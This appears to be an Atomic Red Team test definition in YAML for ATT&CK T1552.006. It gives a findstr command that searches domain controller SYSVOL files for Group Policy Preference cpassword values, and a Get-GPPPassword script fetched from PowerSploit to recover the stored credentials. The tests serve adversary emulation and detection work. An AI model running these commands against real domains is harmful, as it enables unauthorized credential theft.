@@ -1,0 +1,40 @@
+technique_id: T1552.006
+name: 'Unsecured Credentials: Group Policy Preferences'
+platform: windows
+tests:
+- name: GPP Passwords (findstr)
+  description: Look for the encrypted cpassword value within Group Policy Preference
+    files on the Domain Controller. This value can be decrypted with gpp-decrypt on
+    Kali Linux.
+  command: 'findstr /S cpassword %logonserver%\sysvol\*.xml
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: GPP Passwords (Get-GPPPassword)
+  description: 'Look for the encrypted cpassword value within Group Policy Preference
+    files on the Domain Controller.
+
+    This test is intended to be run from a domain joined workstation, not on the Domain
+    Controller itself.
+
+    The Get-GPPPasswords.ps1 executed during this test can be obtained using the get-prereq_commands.
+
+
+    Successful test execution will either display the credentials found in the GPP
+    files or indicate "No preference files found".'
+  command: '. "#{gpp_script_path}"
+
+    Get-GPPPassword -Verbose
+
+    '
+  cleanup: ''
+  input_arguments:
+    gpp_script_url:
+      description: URL of the Get-GPPPassword PowerShell Script
+      type: url
+      default: https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/87630cac639f29c2adcb163f661f02890adf4bdd/Exfiltration/Get-GPPPassword.ps1
+    gpp_script_path:
+      description: Path to the Get-GPPPassword PowerShell Script
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\Get-GPPPassword.ps1
